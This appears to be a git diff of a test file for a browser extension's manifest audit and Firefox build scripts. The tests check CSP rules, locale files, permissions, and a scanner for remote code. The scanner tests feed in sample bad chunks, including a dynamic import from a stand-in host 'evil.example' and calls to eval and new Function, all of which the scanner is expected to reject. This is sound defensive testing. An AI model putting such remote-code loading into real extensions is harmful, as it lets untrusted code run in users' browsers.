@@ -6,6 +6,7 @@ import { describe, it } from 'node:test';
 import { DEFAULT_OFFICIAL_SERVER_URL, validateServerUrlInput } from '@webdesk/shared';
 import {
   buildFirefoxExtension,
+  DEFAULT_FIREFOX_DATA_COLLECTION_PERMISSIONS,
   DEFAULT_FIREFOX_MIN_VERSION,
   transformManifestForFirefox,
 } from '../scripts/build-firefox.mjs';
@@ -18,6 +19,8 @@ import {
   toDosDateTime,
 } from '../scripts/pack-extension.mjs';
 import {
+  ALLOWED_STYLE_SRC_ORIGINS,
+  scanDistAssetJsForRemoteCode,
   scanHtmlForForbiddenScripts,
   scanHtmlForInlineEventHandlers,
   scanHtmlForLinkAssets,
@@ -78,22 +81,56 @@ function createTempExtensionFixture(): {
   const manifest = {
     manifest_version: 3,
     minimum_chrome_version: '116',
-    name: 'WebDesk',
+    default_locale: 'zh_CN',
+    name: '__MSG_extName__',
+    short_name: '__MSG_extShortName__',
     version: '1.0.0',
+    description: '__MSG_extDesc__',
     icons: { '16': 'icons/icon-16.png' },
     chrome_url_overrides: { newtab: 'newtab.html' },
-    action: { default_popup: 'popup.html', default_icon: { '16': 'icons/icon-16.png' } },
+    action: {
+      default_title: '__MSG_actionTitle__',
+      default_popup: 'popup.html',
+      default_icon: { '16': 'icons/icon-16.png' },
+    },
     options_ui: { page: 'options.html', open_in_tab: true },
     background: { service_worker: 'background.js', type: 'module' },
     permissions: ['storage', 'contextMenus', 'activeTab'],
-    optional_permissions: ['bookmarks', 'management'],
+    optional_permissions: ['bookmarks', 'management', 'tabs'],
     host_permissions: [`${DEFAULT_OFFICIAL_SERVER_URL}/*`],
     optional_host_permissions: ['https://*/*', 'http://*/*'],
     content_security_policy: {
-      extension_pages:
-        "default-src 'self'; script-src 'self'; worker-src 'self'; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; form-action 'self'; img-src 'self' data: blob: https: http:; font-src 'self' data: https:; style-src 'self' 'unsafe-inline' https:; connect-src 'self' https: http:; frame-src https: http:",
+      extension_pages: `default-src 'self'; script-src 'self'; worker-src 'self'; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; form-action 'self'; img-src 'self' chrome://extension-icon chrome-extension: data: blob: https: http:; font-src 'self' data: https:; style-src 'self' 'unsafe-inline' ${ALLOWED_STYLE_SRC_ORIGINS.join(' ')}; connect-src 'self' https: http:; frame-src https:`,
     },
   };
+
+  const zhMessages = {
+    extName: { message: 'WebDesk 云桌面' },
+    extShortName: { message: 'WebDesk' },
+    extDesc: { message: '浏览器云桌面新标签页，支持浏览器书签直读' },
+    actionTitle: { message: 'WebDesk 云桌面 - 快捷收藏' },
+  };
+  const enMessages = {
+    extName: { message: 'WebDesk Cloud Desktop' },
+    extShortName: { message: 'WebDesk' },
+    extDesc: { message: 'Cloud desktop New Tab with browser bookmarks import' },
+    actionTitle: { message: 'WebDesk Cloud Desktop - Quick Bookmark' },
+  };
+
+  for (const baseDir of [publicDir, distDir]) {
+    fs.mkdirSync(path.join(baseDir, '_locales', 'zh_CN'), { recursive: true });
+    fs.mkdirSync(path.join(baseDir, '_locales', 'en'), { recursive: true });
+    fs.writeFileSync(
+      path.join(baseDir, '_locales', 'zh_CN', 'messages.json'),
+      JSON.stringify(zhMessages, null, 2),
+      'utf8',
+    );
+    fs.writeFileSync(
+      path.join(baseDir, '_locales', 'en', 'messages.json'),
+      JSON.stringify(enMessages, null, 2),
+      'utf8',
+    );
+  }
 
   fs.writeFileSync(
     path.join(publicDir, 'manifest.json'),
@@ -630,7 +667,7 @@ describe('Extension Build Scripts: verify-manifest.mjs & deterministic pack-exte
       assert.equal(secondRun.skipped, true);
 
       // 2. Firefox MV3 manifest transform, isolated dist-firefox build, and full --target=firefox audit
-      assert.equal(DEFAULT_FIREFOX_MIN_VERSION, '128.0');
+      assert.equal(DEFAULT_FIREFOX_MIN_VERSION, '140.0');
       const fixture = createTempExtensionFixture();
       try {
         const chromeManifest = JSON.parse(
@@ -642,13 +679,34 @@ describe('Extension Build Scripts: verify-manifest.mjs & deterministic pack-exte
           scripts: ['background.js'],
           type: 'module',
         });
+        const ffCsp = (
+          ffManifest.content_security_policy as { extension_pages?: string } | undefined
+        )?.extension_pages;
+        assert.ok(ffCsp?.includes("img-src 'self' moz-extension: data: blob: https: http:"));
+        assert.equal(ffCsp?.includes('chrome://extension-icon'), false);
+        assert.equal(ffCsp?.includes('chrome-extension:'), false);
         const gecko = (
           ffManifest.browser_specific_settings as {
-            gecko: { id: string; strict_min_version: string };
+            gecko: {
+              id: string;
+              strict_min_version: string;
+              data_collection_permissions: { required: string[]; optional: string[] };
+            };
           }
         ).gecko;
         assert.equal(gecko.id, 'webdesk@dyos.top');
-        assert.equal(gecko.strict_min_version, '128.0');
+        assert.equal(gecko.strict_min_version, '140.0');
+        assert.deepEqual(gecko.data_collection_permissions, {
+          required: [...DEFAULT_FIREFOX_DATA_COLLECTION_PERMISSIONS.required],
+          optional: [...DEFAULT_FIREFOX_DATA_COLLECTION_PERMISSIONS.optional],
+        });
+
+        // Chrome copy in non-localized manifest fields is automatically scrubbed for Firefox
+        const ffScrubbed = transformManifestForFirefox({
+          ...chromeManifest,
+          description: '支持一键收藏与 Chrome 书签直读',
+        });
+        assert.equal(ffScrubbed.description, '支持一键收藏与 浏览器书签直读');
 
         // Input Chrome manifest was NOT mutated
         assert.equal(chromeManifest.minimum_chrome_version, '116');
@@ -684,20 +742,34 @@ describe('Extension Build Scripts: verify-manifest.mjs & deterministic pack-exte
         assert.ok(ffPacked.outZipPath.endsWith('webdesk-extension-firefox-v1.0.0.zip'));
         assert.ok(fs.existsSync(ffPacked.outZipPath));
 
-        // Firefox audit rejects strict_min_version < 128.0, invalid gecko.id, and forbidden globals in background.scripts chunks
+        // Firefox audit rejects strict_min_version < 140.0, invalid gecko.id, invalid/missing data_collection_permissions,
+        // forbidden globals in background.scripts chunks, and reports dynamic `dist-firefox/` paths (not hardcoded `dist/`)
         const badFfManifest = structuredClone(ffManifest);
         (
           badFfManifest.browser_specific_settings as {
-            gecko: { id: string; strict_min_version: string };
+            gecko: {
+              id: string;
+              strict_min_version: string;
+              data_collection_permissions?: { required: string[]; optional?: string[] };
+            };
           }
         ).gecko = {
           id: 'not-a-valid-addon-id',
-          strict_min_version: '121.0',
+          strict_min_version: '128.0',
+          data_collection_permissions: {
+            required: ['none', 'authenticationInfo'],
+            optional: ['unknownCategory'],
+          },
         };
         fs.writeFileSync(ffBuild.manifestPath, JSON.stringify(badFfManifest, null, 2), 'utf8');
         fs.writeFileSync(
           path.join(ffBuild.outDir, 'assets', 'shared.js'),
           'export const bad = window.location.href;\n',
+          'utf8',
+        );
+        fs.writeFileSync(
+          path.join(ffBuild.outDir, 'newtab.html'),
+          '<!doctype html><html><body><script type="module" src="./assets/app.js"></script></body></html>',
           'utf8',
         );
         const ffAuditBad = verifyExtensionManifest({
@@ -708,13 +780,252 @@ describe('Extension Build Scripts: verify-manifest.mjs & deterministic pack-exte
         });
         assert.equal(ffAuditBad.ok, false);
         assert.ok(ffAuditBad.errors.some((e: string) => e.includes('gecko.id')));
-        assert.ok(ffAuditBad.errors.some((e: string) => e.includes('strict_min_version >= 128.0')));
+        assert.ok(ffAuditBad.errors.some((e: string) => e.includes('strict_min_version >= 140.0')));
+        assert.ok(
+          ffAuditBad.errors.some((e: string) =>
+            e.includes('data_collection_permissions.required cannot combine "none"'),
+          ),
+        );
+        assert.ok(
+          ffAuditBad.errors.some((e: string) =>
+            e.includes('data_collection_permissions.optional entry "unknownCategory"'),
+          ),
+        );
         assert.ok(ffAuditBad.errors.some((e: string) => e.includes('disallowed DOM global')));
+        assert.ok(
+          ffAuditBad.errors.some((e: string) => e.includes('extension/dist-firefox/newtab.html')),
+          `Expected dynamic dist-firefox/ error path, got: ${JSON.stringify(ffAuditBad.errors)}`,
+        );
       } finally {
         fixture.cleanup();
       }
     } finally {
       fs.rmSync(tmpDir, { recursive: true, force: true });
+    }
+  });
+
+  it('audits dist/assets/*.js for non-constant dynamic import(), eval(), new Function(), tight CSP allowlist, and _locales completeness', () => {
+    // 1. Direct scanner unit tests: allow Vite constant local chunk import(), reject dynamic expressions & eval
+    const cleanChunk = [
+      'const re = /["\']/g;',
+      'const str = "eval(1) new Function() import(x)";',
+      'export const loadApp = () => import("./App-1234abcd.js");',
+      "export const loadStore = () => import('./store-5678ef90.js');",
+    ].join('\n');
+    assert.deepEqual(scanDistAssetJsForRemoteCode(cleanChunk, 'dist/assets/entry.js'), []);
+
+    const badDynamicExpr = scanDistAssetJsForRemoteCode(
+      'export function load(mod) { return import(mod); }',
+      'dist/assets/bad.js',
+    );
+    assert.ok(badDynamicExpr.some((e: string) => e.includes('non-constant dynamic import')));
+
+    const badTemplateExpr = scanDistAssetJsForRemoteCode(
+      `export function load(name) { return import(\`./chunks/$\{name}.js\`); }`,
+      'dist/assets/bad2.js',
+    );
+    assert.ok(badTemplateExpr.some((e: string) => e.includes('non-constant dynamic import')));
+
+    const badRemoteImport = scanDistAssetJsForRemoteCode(
+      'export const remote = () => import("https://evil.example/code.js");',
+      'dist/assets/bad3.js',
+    );
+    assert.ok(badRemoteImport.some((e: string) => e.includes('remote dynamic import')));
+
+    const badEvalAndFunc = scanDistAssetJsForRemoteCode(
+      'const a = eval("1+1"); const b = new Function("return 2");',
+      'dist/assets/bad4.js',
+    );
+    assert.ok(badEvalAndFunc.some((e: string) => e.includes('eval(')));
+    assert.ok(badEvalAndFunc.some((e: string) => e.includes('new Function(')));
+
+    // 2. Integration test on fixture: dist/assets/*.js dynamic import(), broad CSP, and missing _locales key
+    const fixture = createTempExtensionFixture();
+    try {
+      fs.writeFileSync(
+        path.join(fixture.distDir, 'assets', 'app.js'),
+        'const load = (u) => import(u); console.log(load);\n',
+        'utf8',
+      );
+      const dynRes = verifyExtensionManifest({
+        extensionDir: fixture.extDir,
+        verifyDist: true,
+        expectedOfficialServerUrl: DEFAULT_OFFICIAL_SERVER_URL,
+      });
+      assert.equal(dynRes.ok, false);
+      assert.ok(
+        dynRes.errors.some(
+          (e: string) => e.includes('dist/assets/app.js') && e.includes('dynamic import'),
+        ),
+      );
+
+      // Restore clean app.js; test broad style-src `https:` and `frame-src https: http:` rejection
+      fs.writeFileSync(
+        path.join(fixture.distDir, 'assets', 'app.js'),
+        'export const lazy = () => import("./shared.js");\n',
+        'utf8',
+      );
+      const manifest = JSON.parse(
+        fs.readFileSync(path.join(fixture.distDir, 'manifest.json'), 'utf8'),
+      );
+      manifest.content_security_policy.extension_pages =
+        "default-src 'self'; script-src 'self'; worker-src 'self'; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; form-action 'self'; img-src 'self' data: blob: https: http:; font-src 'self' data: https:; style-src 'self' 'unsafe-inline' https:; connect-src 'self' https: http:; frame-src https: http:";
+      fs.writeFileSync(
+        path.join(fixture.distDir, 'manifest.json'),
+        JSON.stringify(manifest, null, 2),
+        'utf8',
+      );
+      fs.writeFileSync(
+        path.join(fixture.extDir, 'public', 'manifest.json'),
+        JSON.stringify(manifest, null, 2),
+        'utf8',
+      );
+      // Remove a referenced key from en locale to verify i18n check
+      fs.writeFileSync(
+        path.join(fixture.distDir, '_locales', 'en', 'messages.json'),
+        JSON.stringify({ extName: { message: 'WebDesk' } }, null, 2),
+        'utf8',
+      );
+
+      const cspAndLocaleBad = verifyExtensionManifest({
+        extensionDir: fixture.extDir,
+        verifyDist: true,
+        expectedOfficialServerUrl: DEFAULT_OFFICIAL_SERVER_URL,
+      });
+      assert.equal(cspAndLocaleBad.ok, false);
+      assert.ok(
+        cspAndLocaleBad.errors.some((e: string) =>
+          e.includes('"img-src" must include "chrome://extension-icon"'),
+        ),
+      );
+      assert.ok(
+        cspAndLocaleBad.errors.some(
+          (e: string) => e.includes('"style-src"') && e.includes('"https:"'),
+        ),
+      );
+      assert.ok(
+        cspAndLocaleBad.errors.some(
+          (e: string) => e.includes('"frame-src"') && e.includes('http:'),
+        ),
+      );
+      assert.ok(cspAndLocaleBad.errors.some((e: string) => e.includes('__MSG_extDesc__')));
+
+      // Overly broad `chrome:` in img-src must be rejected in favor of `chrome://extension-icon`
+      const broadChromeManifest = JSON.parse(
+        fs.readFileSync(path.join(fixture.distDir, 'manifest.json'), 'utf8'),
+      );
+      broadChromeManifest.content_security_policy.extension_pages = `default-src 'self'; script-src 'self'; worker-src 'self'; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; form-action 'self'; img-src 'self' chrome: chrome://extension-icon data: blob: https: http:; font-src 'self' data: https:; style-src 'self' 'unsafe-inline' ${ALLOWED_STYLE_SRC_ORIGINS.join(' ')}; connect-src 'self' https: http:; frame-src https:`;
+      fs.writeFileSync(
+        path.join(fixture.distDir, 'manifest.json'),
+        JSON.stringify(broadChromeManifest, null, 2),
+        'utf8',
+      );
+      fs.writeFileSync(
+        path.join(fixture.extDir, 'public', 'manifest.json'),
+        JSON.stringify(broadChromeManifest, null, 2),
+        'utf8',
+      );
+      const broadChromeRes = verifyExtensionManifest({
+        extensionDir: fixture.extDir,
+        verifyDist: true,
+        expectedOfficialServerUrl: DEFAULT_OFFICIAL_SERVER_URL,
+      });
+      assert.equal(broadChromeRes.ok, false);
+      assert.ok(
+        broadChromeRes.errors.some((e: string) =>
+          e.includes('must NOT allow overly broad "chrome:"'),
+        ),
+      );
+    } finally {
+      fixture.cleanup();
+    }
+  });
+
+  it('strictly forbids resident "tabs" permission while requiring "tabs" in optional_permissions for Chrome and Firefox', () => {
+    const fixture = createTempExtensionFixture();
+    try {
+      const baseManifest = JSON.parse(
+        fs.readFileSync(path.join(fixture.extDir, 'public', 'manifest.json'), 'utf8'),
+      );
+
+      // 1. Resident "tabs" in permissions MUST be rejected
+      const residentTabs = structuredClone(baseManifest);
+      residentTabs.permissions = ['storage', 'contextMenus', 'activeTab', 'tabs'];
+      fs.writeFileSync(
+        path.join(fixture.extDir, 'public', 'manifest.json'),
+        JSON.stringify(residentTabs, null, 2),
+        'utf8',
+      );
+      fs.writeFileSync(
+        path.join(fixture.distDir, 'manifest.json'),
+        JSON.stringify(residentTabs, null, 2),
+        'utf8',
+      );
+      const residentRes = verifyExtensionManifest({
+        extensionDir: fixture.extDir,
+        verifyDist: true,
+        expectedOfficialServerUrl: DEFAULT_OFFICIAL_SERVER_URL,
+      });
+      assert.equal(residentRes.ok, false);
+      assert.ok(
+        residentRes.errors.some((e: string) =>
+          e.includes('Permission "tabs" must be on-demand in optional_permissions'),
+        ),
+      );
+
+      // 2. Missing "tabs" in optional_permissions MUST be rejected
+      const missingOptTabs = structuredClone(baseManifest);
+      missingOptTabs.optional_permissions = ['bookmarks', 'management'];
+      fs.writeFileSync(
+        path.join(fixture.extDir, 'public', 'manifest.json'),
+        JSON.stringify(missingOptTabs, null, 2),
+        'utf8',
+      );
+      fs.writeFileSync(
+        path.join(fixture.distDir, 'manifest.json'),
+        JSON.stringify(missingOptTabs, null, 2),
+        'utf8',
+      );
+      const missingRes = verifyExtensionManifest({
+        extensionDir: fixture.extDir,
+        verifyDist: true,
+        expectedOfficialServerUrl: DEFAULT_OFFICIAL_SERVER_URL,
+      });
+      assert.equal(missingRes.ok, false);
+      assert.ok(
+        missingRes.errors.some((e: string) =>
+          e.includes('Expected "tabs" to be declared in optional_permissions'),
+        ),
+      );
+
+      // 3. Restoring "tabs" strictly in optional_permissions passes both Chrome and Firefox audits
+      fs.writeFileSync(
+        path.join(fixture.extDir, 'public', 'manifest.json'),
+        JSON.stringify(baseManifest, null, 2),
+        'utf8',
+      );
+      fs.writeFileSync(
+        path.join(fixture.distDir, 'manifest.json'),
+        JSON.stringify(baseManifest, null, 2),
+        'utf8',
+      );
+      const chromeOk = verifyExtensionManifest({
+        extensionDir: fixture.extDir,
+        verifyDist: true,
+        expectedOfficialServerUrl: DEFAULT_OFFICIAL_SERVER_URL,
+      });
+      assert.equal(chromeOk.ok, true, `Chrome errors: ${JSON.stringify(chromeOk.errors)}`);
+
+      buildFirefoxExtension({ extensionDir: fixture.extDir });
+      const ffOk = verifyExtensionManifest({
+        extensionDir: fixture.extDir,
+        target: 'firefox',
+        verifyDist: true,
+        expectedOfficialServerUrl: DEFAULT_OFFICIAL_SERVER_URL,
+      });
+      assert.equal(ffOk.ok, true, `Firefox errors: ${JSON.stringify(ffOk.errors)}`);
+    } finally {
+      fixture.cleanup();
     }
   });
 });
